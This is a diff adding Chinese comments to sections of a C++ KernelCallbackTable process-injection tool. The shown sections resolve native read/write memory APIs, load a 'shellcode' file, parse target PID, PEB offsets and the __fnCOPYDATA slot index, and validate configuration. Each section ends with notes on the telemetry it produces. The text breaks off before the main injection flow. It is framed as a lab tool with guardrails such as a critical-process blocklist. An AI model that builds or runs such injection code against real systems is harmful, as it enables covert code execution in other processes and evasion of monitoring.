+// smss/csrss/wininit/services/lsass/winlogon/svchost/lsaiso/dwm/explorer）。
+// 输入文件名，命中返回 true，由 Run 记 target.reject 并退出 1；仅为辅助护栏，不构成安全边界。
 bool IsBlockedImage(const std::wstring& name) {
     static const wchar_t* kBlocked[] = {
         L"system", L"registry", L"memcompression", L"smss.exe", L"csrss.exe",
         L"wininit.exe", L"services.exe", L"lsass.exe", L"winlogon.exe",
         L"svchost.exe", L"lsaiso.exe", L"dwm.exe", L"explorer.exe"
     };
-    for (const wchar_t* b : kBlocked) if (name == b) return true;
+    for (const wchar_t* b : kBlocked) if (name == b) return true;  // 精确匹配黑名单项
     return false;
 }
+// IsCanonicalUserAddress：校验读出的指针是否为规范用户态地址（非空、8 字节对齐、≤0x00007FFFFFFFFFFF）。
+// 用于过滤 PEB 字段或回调槽位因偏移错误读到的垃圾值，返回 true 表示通过。
 bool IsCanonicalUserAddress(ULONG_PTR a) {
     return a != 0 && (a % sizeof(ULONG_PTR)) == 0 && a <= 0x00007FFFFFFFFFFFULL;
 }
-// 校验 __fnCOPYDATA 原指针确在目标 user32.dll 内，防止误用错误槽位索引。
+// IsInsideUser32：校验 __fnCOPYDATA 原指针是否落在目标进程 user32.dll 模块区间内，
+// 防止槽位索引错误导致误改其他回调。输入地址与 pid，用 CreateToolhelp32Snapshot 枚举模块；
+// 快照失败或找不到 user32.dll 返回 false（保守拒绝）。
 bool IsInsideUser32(ULONG_PTR addr, DWORD pid) {
-    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE | TH32CS_SNAPMODULE32, pid);
-    if (snap == INVALID_HANDLE_VALUE) return false;
-    HandleGuard g(snap); MODULEENTRY32W me{}; me.dwSize = sizeof(me);
+    HANDLE snap = CreateToolhelp32Snapshot(TH32CS_SNAPMODULE | TH32CS_SNAPMODULE32, pid);  // 同时枚举 32/64 位模块
+    if (snap == INVALID_HANDLE_VALUE) return false;  // 快照失败：无法验证，按失败处理
+    HandleGuard g(snap); MODULEENTRY32W me{}; me.dwSize = sizeof(me);  // 守卫确保快照句柄必关闭，并初始化结构大小
     for (BOOL ok = Module32FirstW(snap, &me); ok; ok = Module32NextW(snap, &me)) {
-        if (_wcsicmp(me.szModule, L"user32.dll") == 0) {
+        if (_wcsicmp(me.szModule, L"user32.dll") == 0) {  // 不区分大小写匹配模块名
             ULONG_PTR base = reinterpret_cast<ULONG_PTR>(me.modBaseAddr);
-            return addr >= base && addr < base + me.modBaseSize;
+            return addr >= base && addr < base + me.modBaseSize;  // 半开区间 [base, base+size)
         }
     }
-    return false;
+    return false;  // 未找到 user32.dll
 }
+// WindowSearch：EnumWindows 回调的上下文。pid 为目标进程 ID，found 保存首个可见顶层窗口句柄。
 struct WindowSearch { DWORD pid = 0; HWND found = nullptr; };
+// EnumWindowCb：EnumWindows 的逐窗口回调。输入 hwnd 与 lp（WindowSearch*），始终返回 TRUE 继续枚举；
+// 仅当窗口属于目标 PID、可见、无 Owner 且尚未找到时记录 found，取首个可见顶层窗口。
 BOOL CALLBACK EnumWindowCb(HWND hwnd, LPARAM lp) {
     auto* s = reinterpret_cast<WindowSearch*>(lp); DWORD pid = 0;
     if (GetWindowThreadProcessId(hwnd, &pid) != 0 && pid == s->pid && IsWindowVisible(hwnd) && GetWindow(hwnd, GW_OWNER) == nullptr && !s->found) {
         s->found = hwnd; // 取目标 PID 的首个可见顶层窗口
     }
-    return TRUE;
+    return TRUE;  // 继续枚举其余窗口
 }
+```
+条件：见卡头前提；本段另需目标进程可创建模块快照且存在可见顶层窗口，否则对应护栏返回 `false`/未找到并由调用方退出 1/3。
+检测/噪声：本段无独立写入；`CreateToolhelp32Snapshot`/`EnumWindows` 为只读本地查询，通常不产生目标侧遥测；守卫动作随主流程（Run 的失败与恢复分支）触发。
+
+### 5. ntdll 导出解析、版本与桩文件读取
+
+本段提供 `LoadNativeApi`、`LocalBuildNumber`、`LoadPayload` 与 `ReadRemoteExact`：从已加载的 `ntdll.dll` 解析四个原生导出，读取本机 OS 构建号，把自备无害桩限制在 1 B–16 MiB 内一次读满，并提供带短读拒绝的远程精确读取。导出缺失或构建号不匹配退出 3，桩文件不可读/超长/短读按 1/2/3/4 返回，均不打开目标进程。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 5/10 段：ntdll 导出解析、版本与桩文件读取
+// LoadNativeApi：从已加载 ntdll.dll 解析四个导出地址并写入 api。
+// 返回 true 表示四个指针均非空；任一为空返回 false，Run 记 api.fail 并退出 3（E_VERIFY），不打开目标进程。
 bool LoadNativeApi(NativeApi& api) {
-    HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
-    if (!ntdll) return false;
-    api.QueryInformationProcess = reinterpret_cast<PNtQueryInformationProcess>(GetProcAddress(ntdll, "NtQueryInformationProcess"));
-    api.ReadVirtualMemory = reinterpret_cast<PNtReadVirtualMemory>(GetProcAddress(ntdll, "NtReadVirtualMemory"));
-    api.WriteVirtualMemory = reinterpret_cast<PNtWriteVirtualMemory>(GetProcAddress(ntdll, "NtWriteVirtualMemory"));
-    api.RtlGetVersion = reinterpret_cast<PRtlGetVersion>(GetProcAddress(ntdll, "RtlGetVersion"));
-    return api.QueryInformationProcess && api.ReadVirtualMemory && api.WriteVirtualMemory && api.RtlGetVersion;
+    HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");  // 取已加载模块，不增加引用计数、无需释放
+    if (!ntdll) return false;  // ntdll 缺失：无法继续
+    api.QueryInformationProcess = reinterpret_cast<PNtQueryInformationProcess>(GetProcAddress(ntdll, "NtQueryInformationProcess"));  // 查询 PBI/保护信息
+    api.ReadVirtualMemory = reinterpret_cast<PNtReadVirtualMemory>(GetProcAddress(ntdll, "NtReadVirtualMemory"));  // 读 PEB/参数/回调表
+    api.WriteVirtualMemory = reinterpret_cast<PNtWriteVirtualMemory>(GetProcAddress(ntdll, "NtWriteVirtualMemory"));  // 覆写与恢复回调槽位
+    api.RtlGetVersion = reinterpret_cast<PRtlGetVersion>(GetProcAddress(ntdll, "RtlGetVersion"));  // 读取本机真实构建号
+    return api.QueryInformationProcess && api.ReadVirtualMemory && api.WriteVirtualMemory && api.RtlGetVersion;  // 四个导出全部就绪才算成功
 }
+// LocalBuildNumber：通过 RtlGetVersion 读取本机 OS 构建号。输入 api，
+// 返回 dwBuildNumber；调用失败返回 0，由 Run 记 os.build_mismatch 并退出 3（E_VERSION）。
 uint32_t LocalBuildNumber(const NativeApi& api) {
-    RTL_OSVERSIONINFOW vi{}; vi.dwOSVersionInfoSize = sizeof(vi);
-    return api.RtlGetVersion(&vi) == 0 ? vi.dwBuildNumber : 0;
+    RTL_OSVERSIONINFOW vi{}; vi.dwOSVersionInfoSize = sizeof(vi);  // 初始化结构并声明大小
+    return api.RtlGetVersion(&vi) == 0 ? vi.dwBuildNumber : 0;  // 成功返回构建号，失败返回 0 作为哨兵
 }
+// LoadPayload：读取自备无害测试桩文件到 data。输入 path，输出 data、rc 与 err；
+// 返回 true 表示读入完整且长度在 1 B..16 MiB；false 时 rc 取 1/2/3/4，err 为 E_ARG/E_VERIFY 原因。
 bool LoadPayload(const std::string& path, std::vector<unsigned char>& data, int& rc, std::string& err) {
-    if (path.empty() || path.size() > 260) { rc = kExitArg; err = "E_ARG: shellcode_file path invalid"; return false; }
-    std::ifstream f(path, std::ios::binary | std::ios::ate);
+    if (path.empty() || path.size() > 260) { rc = kExitArg; err = "E_ARG: shellcode_file path invalid"; return false; }  // D02 路径长度 1..260
+    std::ifstream f(path, std::ios::binary | std::ios::ate);  // 二进制打开并定位末尾以取文件大小
     if (!f) {
-        rc = (GetLastError() == ERROR_ACCESS_DENIED) ? kExitPerm : kExitArg;
+        rc = (GetLastError() == ERROR_ACCESS_DENIED) ? kExitPerm : kExitArg;  // 拒绝访问归 4，其余打开失败归 1
         err = "E_NOT_FOUND: cannot open shellcode_file"; return false;
     }
-    std::streamoff size = f.tellg();
+    std::streamoff size = f.tellg();  // 以文件长度作为预期读取字节数
     if (size < 1 || static_cast<unsigned long long>(size) > kMaxPayloadBytes) {
-        rc = kExitVerify; err = "E_VERIFY: payload size must be 1 B..16 MiB"; return false;
+        rc = kExitVerify; err = "E_VERIFY: payload size must be 1 B..16 MiB"; return false;  // 空文件或超 16 MiB 直接拒绝
     }
-    data.resize(static_cast<size_t>(size));
-    f.seekg(0, std::ios::beg); f.read(reinterpret_cast<char*>(data.data()), size);
+    data.resize(static_cast<size_t>(size));  // 按预期长度分配缓冲
+    f.seekg(0, std::ios::beg); f.read(reinterpret_cast<char*>(data.data()), size);  // 回开头一次读满
     if (static_cast<size_t>(f.gcount()) != data.size()) {
-        rc = kExitVerify; err = "E_VERIFY: short read of shellcode_file"; return false;
+        rc = kExitVerify; err = "E_VERIFY: short read of shellcode_file"; return false;  // 短读按校验失败处理，不使用不完整桩
     }
-    return true;
+    return true;  // 桩文件完整读入
 }
+// ReadRemoteExact：经 NtReadVirtualMemory 从目标地址 addr 精确读取 len 字节到 buf。
+// 返回 true 需同时满足 NT_SUCCESS 与 got == len；任一不符即返回 false，由调用方归 E_VERIFY 并终止流程。
 bool ReadRemoteExact(const NativeApi& api, HANDLE hProc, PVOID addr, PVOID buf, SIZE_T len) {
-    SIZE_T got = 0;
-    return NT_SUCCESS(api.ReadVirtualMemory(hProc, addr, buf, len, &got)) && got == len;
+    SIZE_T got = 0;  // 接收实际读取字节数
+    return NT_SUCCESS(api.ReadVirtualMemory(hProc, addr, buf, len, &got)) && got == len;  // 拒绝短读，避免用残缺数据解析指针
 }
+```
+条件：见卡头前提；本段另需 `ntdll.dll` 正常加载且 `<SHELLCODE_FILE>` 指向可读的 1 B–16 MiB 无害测试桩文件。
+检测/噪声：打开并读取本地桩文件属于文件访问，可被文件审计记录；`GetModuleHandleW`/`GetProcAddress` 与 `RtlGetVersion` 属常规进程加载查询，不单独对应注入行为。
+
+### 6. 命令行解析与四层字段覆盖辅助
+
+本段定义 `Cli` 结构与 `ParseCli`、`ApplyJsonUint`、`ApplyEnvUint`：逐个解析布局、占位符与运行选项，按十进制 uint32_t 与枚举做语法校验，并提供 JSON/环境变量整数字段的统一取值与显式来源标记。未知参数、缺值、非法级别或 `--timeout-ms` 越界返回 1（`E_ARG`），JSON/环境数值类型不符由 `MergeConfig` 归 3（`E_VERIFY`）。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 6/10 段：命令行解析与四层字段覆盖辅助
 // ===== 6) 配置合并：命令行 > CSKF_* 环境变量 > JSON > 编译期默认宏 =====
+// Cli：命令行解析结果。各 bool 标记记录选项是否显式出现，用于最高优先级覆盖；
+// 数值字段先经 ParseUint32 校验，timeoutVal 默认 5000 且限制 100..600000。
 struct Cli {
     bool pid = false, shellcode = false, config = false, logLevel = false, labRoot = false, timeout = false;
     bool build = false, pebParams = false, pebCallback = false, paramsCallback = false, slot = false;
@@ -445,144 +587,174 @@ struct Cli {
     std::string shellcodeVal, configVal, logLevelVal, labRootVal;
     bool selfTest = false, help = false;
 };
+// ParseCli：解析 argc/argv 并写入 Cli。输入命令行与输出 c；返回 kExitOk 表示语法合法，
+// 未知参数、缺值、非十进制整数、非法日志级别或 --timeout-ms 越界均返回 kExitArg（1）。
+// --help 命中后立即 break，不再解析后续参数。
 int ParseCli(int argc, char** argv, Cli& c) {
-    for (int i = 1; i < argc; ++i) {
-        std::string a = argv[i];
+    for (int i = 1; i < argc; ++i) {  // 从第一个参数开始单遍扫描
+        std::string a = argv[i];  // 复制当前参数便于比较与后续报错
+        // Val lambda：读取当前选项的下一个参数到 out；缺值时返回 false，成功时前移 i 跳过已消费值。
         auto Val = [&](std::string& out) -> bool {
-            if (i + 1 >= argc) return false;
-            out = argv[++i]; return true;
+            if (i + 1 >= argc) return false;  // 已是最后一个参数：缺值
+            out = argv[++i]; return true;  // 取下一个参数并前移下标
         };
+        // Uint lambda：先取下一个参数再按十进制无符号整数解析，二者任一失败即返回 false。
         auto Uint = [&](uint32_t& out) -> bool {
             std::string v; return Val(v) && ParseUint32(v, out);
         };
-        if (a == "--help") { c.help = true; break; }
-        else if (a == "--selftest") c.selfTest = true;
-        else if (a == "--pid") { if (!Uint(c.pidVal)) return kExitArg; c.pid = true; }
-        else if (a == "--shellcode") { if (!Val(c.shellcodeVal)) return kExitArg; c.shellcode = true; }
-        else if (a == "--config") { if (!Val(c.configVal)) return kExitArg; c.config = true; }
-        else if (a == "--log-level") { int lvl = 0; if (!Val(c.logLevelVal) || !ParseLogLevel(c.logLevelVal, lvl)) return kExitArg; c.logLevel = true; }
-        else if (a == "--lab-root") { if (!Val(c.labRootVal)) return kExitArg; c.labRoot = true; }
-        else if (a == "--timeout-ms") { if (!Uint(c.timeoutVal) || c.timeoutVal < 100 || c.timeoutVal > 600000) return kExitArg; c.timeout = true; }
-        else if (a == "--build-number") { if (!Uint(c.buildVal)) return kExitArg; c.build = true; }
-        else if (a == "--peb-params-offset") { if (!Uint(c.pebParamsVal)) return kExitArg; c.pebParams = true; }
-        else if (a == "--peb-callback-offset") { if (!Uint(c.pebCallbackVal)) return kExitArg; c.pebCallback = true; }
-        else if (a == "--params-callback-offset") { if (!Uint(c.paramsCallbackVal)) return kExitArg; c.paramsCallback = true; }
-        else if (a == "--slot-index") { if (!Uint(c.slotVal)) return kExitArg; c.slot = true; }
+        if (a == "--help") { c.help = true; break; }  // 仅帮助请求：立即停止解析
+        else if (a == "--selftest") c.selfTest = true;  // 仅离线自检开关
+        else if (a == "--pid") { if (!Uint(c.pidVal)) return kExitArg; c.pid = true; }  // 目标 PID 与显式标记
+        else if (a == "--shellcode") { if (!Val(c.shellcodeVal)) return kExitArg; c.shellcode = true; }  // 桩文件路径
+        else if (a == "--config") { if (!Val(c.configVal)) return kExitArg; c.config = true; }  // 显式配置入口路径
+        else if (a == "--log-level") { int lvl = 0; if (!Val(c.logLevelVal) || !ParseLogLevel(c.logLevelVal, lvl)) return kExitArg; c.logLevel = true; }  // 枚举值在命令行即校验
+        else if (a == "--lab-root") { if (!Val(c.labRootVal)) return kExitArg; c.labRoot = true; }  // 可选目标映像前缀护栏
+        else if (a == "--timeout-ms") { if (!Uint(c.timeoutVal) || c.timeoutVal < 100 || c.timeoutVal > 600000) return kExitArg; c.timeout = true; }  // 限制 100..600000 ms
+        else if (a == "--build-number") { if (!Uint(c.buildVal)) return kExitArg; c.build = true; }  // 目标构建号
+        else if (a == "--peb-params-offset") { if (!Uint(c.pebParamsVal)) return kExitArg; c.pebParams = true; }  // PEB 中 ProcessParameters 偏移
+        else if (a == "--peb-callback-offset") { if (!Uint(c.pebCallbackVal)) return kExitArg; c.pebCallback = true; }  // PEB 中回调表指针偏移
+        else if (a == "--params-callback-offset") { if (!Uint(c.paramsCallbackVal)) return kExitArg; c.paramsCallback = true; }  // 参数结构中回调表偏移
+        else if (a == "--slot-index") { if (!Uint(c.slotVal)) return kExitArg; c.slot = true; }  // __fnCOPYDATA 槽位索引
         else return kExitArg; // 未知参数或缺值 -> 1 (E_ARG)
     }
-    return kExitOk;
+    return kExitOk;  // 全部参数合法
 }
+// ApplyJsonUint：从 JSON 字段表读取整数键 key 到 v，成功时置 set=true。
+// 字段缺失返回 true 且不改 set；字段存在但非数字或超出 uint32_t 返回 false，由 MergeConfig 归 E_VERIFY(3)。
 bool ApplyJsonUint(const JsonObject& o, const char* key, uint32_t& v, bool& set) {
-    auto it = o.find(key); if (it == o.end()) return true;
-    if (!it->second.isNumber || !ParseUint32(it->second.text, v)) return false;
-    set = true; return true;
+    auto it = o.find(key); if (it == o.end()) return true;  // 缺失字段由后续层决定
+    if (!it->second.isNumber || !ParseUint32(it->second.text, v)) return false;  // 类型/范围不符即拒绝
+    set = true; return true;  // 标记该布局字段已有显式来源
 }
+// ApplyEnvUint：读取非空的 CSKF_* 数字环境变量到 v，成功时置 set=true。
+// 变量未设置或为空返回 true 且不改 set；存在但非 uint32_t 返回 false，由 MergeConfig 归 E_VERIFY(3)。
 bool ApplyEnvUint(const char* env, uint32_t& v, bool& set) {
-    std::string s; if (!GetEnv(env, s)) return true;
-    if (!ParseUint32(s, v)) return false;
-    set = true; return true;
+    std::string s; if (!GetEnv(env, s)) return true;  // 空或未设置视为不覆盖
+    if (!ParseUint32(s, v)) return false;  // 如 CSKF_TARGET_PID=abc 按 E_VERIFY 拒绝
+    set = true; return true;  // 标记显式来源
 }
+```
+条件：见卡头前提；本段另需命令行参数按 ANSI 代码页传入，数值选项仅接受不带符号的十进制 uint32_t。
+检测/噪声：无独立行为，随主流程（配置合并 MergeConfig）触发；纯参数解析不产生目标侧改动，工具进程启动的命令行可由 Sysmon 1/4688 记录。
+
+### 7. 四层配置合并与布局范围校验
+
+`MergeConfig` 按「编译期默认宏 → JSON → `CSKF_*` 环境变量 → 命令行」的覆盖顺序合并四层配置，对字段类型、日志级别、超时范围、必填占位符与布局范围逐项校验。输入 `argc`/`argv` 与 `log`，输出 `Config`；`--help` 返回 0，参数或必填项缺失返回 1，JSON/类型错误及五项布局未核实或越界返回 3，成功时更新 `log.minLevel` 并记 `config.loaded`。
+
+```cpp
+// KernelCallbackTable注入.cpp 第 7/10 段：四层配置合并与布局范围校验
+// MergeConfig：按 D02 优先级合并四层配置并校验，是 main 的第一个调用。
+// 输入 argc/argv 与 log，输出 cfg；返回 0 表示成功（含仅 --help），
+// 1 表示命令行/必填占位符/显式配置错误（E_ARG），
+// 3 表示 JSON、字段类型、环境数值或布局未核实/越界（E_JSON/E_VERIFY）。
+// 成功时把 cfg.logLevel 写入 log.minLevel；失败时已写 fatal/layout.* 日志供 main 按码退出。
 int MergeConfig(int argc, char** argv, Config& cfg, const Logger& log) {
-    Cli c; int r = ParseCli(argc, argv, c);
-    if (r != kExitOk || c.help) { cfg.help = c.help; return r; }
-    cfg.selfTest = c.selfTest;
+    Cli c; int r = ParseCli(argc, argv, c);  // 先解析命令行，非法参数直接退出 1
+    if (r != kExitOk || c.help) { cfg.help = c.help; return r; }  // --help 不继续读取配置或校验布局
+    cfg.selfTest = c.selfTest;  // 传递离线自检开关
     // 编译期默认宏（仅 D02 固定占位符有靶场默认；布局值无默认）
 #ifdef CSKF_LOG_LEVEL_DEFAULT
-    ParseLogLevel(CSKF_LOG_LEVEL_DEFAULT, cfg.logLevel);
+    ParseLogLevel(CSKF_LOG_LEVEL_DEFAULT, cfg.logLevel);  // 仅在编译时提供宏时生效，可被后续层覆盖
 #endif
 #ifdef CSKF_CONFIG_DEFAULT
-    cfg.configFile = CSKF_CONFIG_DEFAULT;
+    cfg.configFile = CSKF_CONFIG_DEFAULT;  // 默认配置入口路径
 #endif
     std::string envConfig;
-    bool hasEnvConfig = GetEnv("CSKF_CONFIG", envConfig);
-    if (hasEnvConfig) cfg.configFile = envConfig;
+    bool hasEnvConfig = GetEnv("CSKF_CONFIG", envConfig);  // 非空环境变量作为显式配置路径
+    if (hasEnvConfig) cfg.configFile = envConfig;  // 环境变量低于命令行、高于默认宏
     if (c.config) cfg.configFile = c.configVal; // --config 优先于 CSKF_CONFIG
-    bool explicitConfig = c.config || hasEnvConfig;
+    bool explicitConfig = c.config || hasEnvConfig;  // 显式路径必须可读，默认路径不存在可跳过
     // JSON 层：显式指定不存在退出 1；默认路径不存在跳过；语法错误退出 3。
     JsonObject json;
-    std::ifstream f(cfg.configFile, std::ios::binary | std::ios::ate);
+    std::ifstream f(cfg.configFile, std::ios::binary | std::ios::ate);  // 二进制打开并定位末尾取长度
     if (!f) {
         if (explicitConfig) {
-            log.Emit(kError, "fatal", kExitArg, "explicit config file missing", "E_ARG: --config not readable");
+            log.Emit(kError, "fatal", kExitArg, "explicit config file missing", "E_ARG: --config not readable");  // 显式配置不可读：退出 1
             return kExitArg;
         }
     } else {
-        std::streamoff size = f.tellg();
-        std::string text(size > 0 ? static_cast<size_t>(size) : 0, '\0');
-        f.seekg(0, std::ios::beg); f.read(&text[0], text.size());
+        std::streamoff size = f.tellg();  // 取配置字节数，ParseJsonObject 内部再限制 1 MiB
+        std::string text(size > 0 ? static_cast<size_t>(size) : 0, '\0');  // 按文件长度分配文本缓冲
+        f.seekg(0, std::ios::beg); f.read(&text[0], text.size());  // 回开头一次读满
         std::string err;
         if (!ParseJsonObject(text, json, err)) {
-            log.Emit(kError, "fatal", kExitVerify, "invalid config JSON", err);
+            log.Emit(kError, "fatal", kExitVerify, "invalid config JSON", err);  // BOM/语法/重复键/嵌套均归 E_JSON(3)
             return kExitVerify;
         }
     }
-    bool dummy = false;
+    bool dummy = false;  // 占位标记，接收非布局字段的存在性而不修改 cfg
+    // JsonUint/JsonStr lambda：仅做 JSON 字段的类型检查与取值，缺失字段原样跳过。
     auto JsonUint = [&](const char* k, uint32_t& v, bool& set) -> bool {
         return ApplyJsonUint(json, k, v, set);
     };
     auto JsonStr = [&](const char* k, std::string& v) -> bool {
-        auto it = json.find(k); if (it == json.end()) return true;
-        if (!it->second.isString) return false;
+        auto it = json.find(k); if (it == json.end()) return true;  // 缺失字段保持下层值
+        if (!it->second.isString) return false;  // 字符串字段类型不符归 E_VERIFY(3)
         v = it->second.text; return true;
     };
+    // 一次校验全部 JSON 整数字段（含五项布局）与字符串字段；类型不符不打印字段值。
     if (!JsonUint("target_pid", cfg.targetPid, dummy) || !JsonUint("build_number", cfg.layout.buildNumber, cfg.layout.buildNumberSet) || !JsonUint("peb_params_offset", cfg.layout.pebParamsOffset, cfg.layout.pebParamsOffsetSet) || !JsonUint("peb_callback_offset", cfg.layout.pebCallbackOffset, cfg.layout.pebCallbackOffsetSet) || !JsonUint("params_callback_offset", cfg.layout.paramsCallbackOffset, cfg.layout.paramsCallbackOffsetSet) || !JsonUint("slot_index", cfg.layout.copyDataSlotIndex, cfg.layout.copyDataSlotIndexSet) || !JsonUint("timeout_ms", cfg.timeoutMs, dummy) || !JsonStr("shellcode_file", cfg.shellcodeFile) || !JsonStr("lab_root", cfg.labRoot)) {
         log.Emit(kError, "fatal", kExitVerify, "config field type mismatch", "E_VERIFY: integer/string expected");
-        return kExitVerify;
+        return kExitVerify;  // 整数字段为字符串或越界时退出 3
     }
     std::string jl;
-    if (json.count("log_level")) {
+    if (json.count("log_level")) {  // 日志级别为枚举字符串，需单独解析
         jl = json["log_level"].text;
         if (!json["log_level"].isString || !ParseLogLevel(jl, cfg.logLevel)) {
             log.Emit(kError, "fatal", kExitVerify, "invalid log_level", "E_VERIFY: enum");
-            return kExitVerify;
+            return kExitVerify;  // 非法枚举值归 3，不继续合并
         }
     }
-    int unknown = 0;
+    int unknown = 0;  // 未知字段只计数，不输出字段名与值
     static const char* kKnown[] = {"target_pid", "shellcode_file", "log_level", "build_number",
         "peb_params_offset", "peb_callback_offset", "params_callback_offset", "slot_index",
-        "timeout_ms", "lab_root"};
+        "timeout_ms", "lab_root"};  // 本卡识别的十个配置键白名单
     for (const auto& kv : json) {
         bool known = false;
         for (const char* k : kKnown) if (kv.first == k) { known = true; break; }
-        if (!known) ++unknown;
+        if (!known) ++unknown;  // 不在白名单中的键只累加计数
     }
-    if (unknown) log.Emit(kWarn, "config.unknown", kExitOk, "unknown config fields ignored", "", NumField("count", static_cast<unsigned long long>(unknown)));
+    if (unknown) log.Emit(kWarn, "config.unknown", kExitOk, "unknown config fields ignored", "", NumField("count", static_cast<unsigned long long>(unknown)));  // 只记一次计数告警
     // 环境变量层：数字解析失败退出 3 (E_VERIFY)。
     std::string e;
+    // 逐个应用 CSKF_* 数字环境变量，覆盖 JSON 层；任一项非法即退出 3。
     if (!ApplyEnvUint("CSKF_TARGET_PID", cfg.targetPid, dummy) || !ApplyEnvUint("CSKF_BUILD_NUMBER", cfg.layout.buildNumber, cfg.layout.buildNumberSet) || !ApplyEnvUint("CSKF_PEB_PARAMS_OFFSET", cfg.layout.pebParamsOffset, cfg.layout.pebParamsOffsetSet) || !ApplyEnvUint("CSKF_PEB_CALLBACK_OFFSET", cfg.layout.pebCallbackOffset, cfg.layout.pebCallbackOffsetSet) || !ApplyEnvUint("CSKF_PARAMS_CALLBACK_OFFSET", cfg.layout.paramsCallbackOffset, cfg.layout.paramsCallbackOffsetSet) || !ApplyEnvUint("CSKF_COPYDATA_SLOT_INDEX", cfg.layout.copyDataSlotIndex, cfg.layout.copyDataSlotIndexSet) || !ApplyEnvUint("CSKF_TIMEOUT_MS", cfg.timeoutMs, dummy)) {
         log.Emit(kError, "fatal", kExitVerify, "bad CSKF_* numeric env", "E_VERIFY");
-        return kExitVerify;
+        return kExitVerify;  // 如 CSKF_TARGET_PID=abc 归 3
     }
-    if (GetEnv("CSKF_SHELLCODE_FILE", e)) cfg.shellcodeFile = e;
-    if (GetEnv("CSKF_LAB_ROOT", e)) cfg.labRoot = e;
+    if (GetEnv("CSKF_SHELLCODE_FILE", e)) cfg.shellcodeFile = e;  // 非空桩路径覆盖 JSON
+    if (GetEnv("CSKF_LAB_ROOT", e)) cfg.labRoot = e;  // 非空 lab-root 覆盖 JSON
     if (GetEnv("CSKF_LOG_LEVEL", e) && !ParseLogLevel(e, cfg.logLevel)) {
-        log.Emit(kError, "fatal", kExitVerify, "bad CSKF_LOG_LEVEL", "E_VERIFY"); return kExitVerify;
+        log.Emit(kError, "fatal", kExitVerify, "bad CSKF_LOG_LEVEL", "E_VERIFY"); return kExitVerify;  // 非法枚举归 3
     }
     if (cfg.timeoutMs < 100 || cfg.timeoutMs > 600000) {
-        log.Emit(kError, "fatal", kExitVerify, "timeout_ms out of 100..600000", "E_VERIFY"); return kExitVerify;
+        log.Emit(kError, "fatal", kExitVerify, "timeout_ms out of 100..600000", "E_VERIFY"); return kExitVerify;  // 统一校验合并后的超时范围
     }
     // 命令行层最终覆盖（最高优先级）
     if (c.pid) cfg.targetPid = c.pidVal;
     if (c.shellcode) cfg.shellcodeFile = c.shellcodeVal;
-    if (c.logLevel) ParseLogLevel(c.logLevelVal, cfg.logLevel);
+    if (c.logLevel) ParseLogLevel(c.logLevelVal, cfg.logLevel);  // ParseCli 已校验枚举，此处必然成功
     if (c.labRoot) cfg.labRoot = c.labRootVal;
-    if (c.timeout) cfg.timeoutMs = c.timeoutVal;
+    if (c.timeout) cfg.timeoutMs = c.timeoutVal;  // ParseCli 已校验 100..600000
+    // 五项布局值由命令行提供时同时置位显式标记，避免被判定为未核实。
     if (c.build) { cfg.layout.buildNumber = c.buildVal; cfg.layout.buildNumberSet = true; }
     if (c.pebParams) { cfg.layout.pebParamsOffset = c.pebParamsVal; cfg.layout.pebParamsOffsetSet = true; }
     if (c.pebCallback) { cfg.layout.pebCallbackOffset = c.pebCallbackVal; cfg.layout.pebCallbackOffsetSet = true; }
     if (c.paramsCallback) { cfg.layout.paramsCallbackOffset = c.paramsCallbackVal; cfg.layout.paramsCallbackOffsetSet = true; }
     if (c.slot) { cfg.layout.copyDataSlotIndex = c.slotVal; cfg.layout.copyDataSlotIndexSet = true; }
-    log.minLevel = cfg.logLevel;
+    log.minLevel = cfg.logLevel;  // 合并完成后才生效，保证上述 fatal/WARN 按最终级别输出
     // 合并后校验：必填占位符与布局范围。布局不可核实则退出 3，不回退硬编码。
     if (cfg.targetPid == 0 || cfg.targetPid == 4 || cfg.targetPid == GetCurrentProcessId() || cfg.shellcodeFile.empty()) {
         log.Emit(kError, "fatal", kExitArg, "missing or invalid required placeholder", "E_ARG: target_pid/shellcode_file");
-        return kExitArg;
+        return kExitArg;  // PID 0/4/自身或缺桩路径均拒绝
     }
     if (!cfg.layout.Complete()) {
         log.Emit(kError, "layout.unverified", kExitVerify, "build number and layout offsets must be verified on target build", "E_VERIFY: provide --build-number/--peb-params-offset/--peb-callback-offset/--params-callback-offset/--slot-index");
-        return kExitVerify;
+        return kExitVerify;  // 五项缺任一项即退出 3，不打开目标进程
     }
     const LayoutConfig& L = cfg.layout;
+    // sane：核对构建号范围、偏移 8 字节对齐与上限、slotIndex<=8191、
+    // 各偏移+8 落在读取缓冲内，以及表读取字节数不超过 64 KiB，防止畸形值造成越界读。
     bool sane = L.buildNumber >= 1000 && L.buildNumber <= 99999 &&
         L.pebParamsOffset <= 0x100 && (L.pebParamsOffset % 8) == 0 &&
         L.pebCallbackOffset <= 0x100 && (L.pebCallbackOffset % 8) == 0 &&
@@ -593,93 +765,110 @@ int MergeConfig(int argc, char** argv, Config& cfg, const Logger& log) {
         (static_cast<size_t>(L.copyDataSlotIndex) + 1) * sizeof(ULONG_PTR) <= kMaxTableBytes;
     if (!sane) {
         log.Emit(kError, "layout.range", kExitVerify, "layout offsets or slot index out of range", "E_VERIFY: verify with target build symbols/debugger");
-        return kExitVerify;
+        return kExitVerify;  // 越界或非对齐布局在打开进程前拒绝
     }
+    // config.loaded 只记录数值型摘要，不打印配置原文、桩内容或路径
     log.Emit(kInfo, "config.loaded", kExitOk, "config merged", "", NumField("pid", cfg.targetPid) + "," + NumField("os_build", L.buildNumber) +"," + NumField("slot_index", L.copyDataSlotIndex) + "," + NumField("bytes", cfg.timeoutMs));
     return kExitOk;
 }
-// ===== 7) 主流程 =====
-int Run(const Config& cfg, const Logger& log) {
-    NativeApi api{};
+```
+条件：见卡头前提；本段另需显式 `--config`/`CSKF_CONFIG` 路径可读，五项布局值全部显式提供且经目标构建号复核，超时在 100..600000 ms 内。
+检测/噪声：读取本地配置属于本机文件操作，不产生目标侧改动；未知字段只记一次 `config.unknown` 计数 WARN，配置值不整体打印；不创建进程或远程线程。
+
+### 8. 主流程前置准备、目标护栏与 PEB/回调表双路径读校验
+
